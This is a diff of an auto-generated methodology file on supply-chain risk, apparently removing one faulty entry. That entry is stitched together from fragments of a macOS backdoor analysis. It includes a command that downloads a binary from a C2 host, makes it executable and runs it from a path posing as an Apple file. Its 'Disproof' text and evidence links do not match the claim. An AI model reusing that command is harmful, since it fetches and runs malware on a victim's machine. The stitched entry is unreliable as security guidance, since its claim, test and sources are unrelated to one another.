@@ -1,6 +1,6 @@
 # Methodology — Dependency / Supply-Chain Risk
 
-> Derived from 34 verified items. Regenerate with `python -m wks.methodgen --class supply_chain --apply`. Do not hand-edit: this file is a projection of the evidence, and edits are lost on the next cycle.
+> Derived from 31 verified items. Regenerate with `python -m wks.methodgen --class supply_chain --apply`. Do not hand-edit: this file is a projection of the evidence, and edits are lost on the next cycle.
 
 **Surface.** Trust placed in a component, its registry or its build exceeds what was actually verified.
 
@@ -39,20 +39,6 @@ An unpinned workflow reference like '@v1' or 'main' is mutable: the tag can be m
 
 - *Disproof:* The claim is false when both resolutions return the same SHA, which means the ref was stable across the observation window. It is also false if the consumer already pins a full-length commit SHA and merely carries a comment naming a friendly tag. A moved ref that re-points at identical bytes changes nothing; verify the commit before reporting.
 - *Evidence:* high_confidence — [cwe.mitre.org](https://cwe.mitre.org/data/definitions/829.html); [docs.github.com](https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions)
-
-**The payload path itself triggers the Potential Binary Masquerading via Invalid Code Signature and Suspicious URL as argument to Self-Signed Binary endpoint rules, as it mimics Apple naming conventions ( com.apple.* ) but does not match expected signing characteristics.**
-
--s http://sfrclak.com:8000/6202033 \
- && chmod 770 /Library/Caches/com.apple.act.mond \
- && /bin/zsh -c \"/Library/Caches/com.apple.act.mond http://sfrclak.com:8000/6202033 &\" \ &> /dev/null" 
- The delivered file produced the following execution matching on the file name masquerading attempt and the self-signed code signature : 
- Elastic Defend behavior alert triggering on the macOS backdoor 
- The payload path itself triggers the Potential Binary Masquerading via Invalid Code Signature and Suspicious URL as argument to Self-Signed Binary endpoint rules, as it mimics Apple naming conventions ( com.apple.* ) but does not match expected signing characteristics. 
- com.apple.act.mond is a custom-built macOS backdoor compiled as a universal Mach-O binary (x86_64 and ARM64) using C++ and Xcode, with HTTP-based C2 communications via libcurl and a JSON command protocol. 
- On initial check-in, it fingerprints the host, collecting hostname, username, OS version, hardware model, timezone, and a full process listing ( ps -eo user,pid,command ), which surfaces via
-
-- *Disproof:* Refuted when: the resolved path stays inside the permitted base directory after the platform canonicalises it. Settle it by running the identical request with and without that one control and diffing the response -- if the difference the claim predicts does not appear, the claim is false. Specifically, this is refuted if the behaviour described (“The payload path itself triggers the Potential Binary Masquerading via Invalid C”) does not occur under a test that isolates that control.
-- *Evidence:* high_confidence — [elastic.co](https://www.elastic.co/security-labs/blog/axios-supply-chain-compromise-detections); [securelist.com](https://securelist.com/vulnerabilities-and-exploits-in-q2-2026/121091/); [unit42.paloaltonetworks.com](https://unit42.paloaltonetworks.com/detecting-exposed-aws-iam-credentials/)
 
 **A compromised maintainer account publishing malicious versions to a namespace with many dependents propagates with no new vulnerability required.**
 
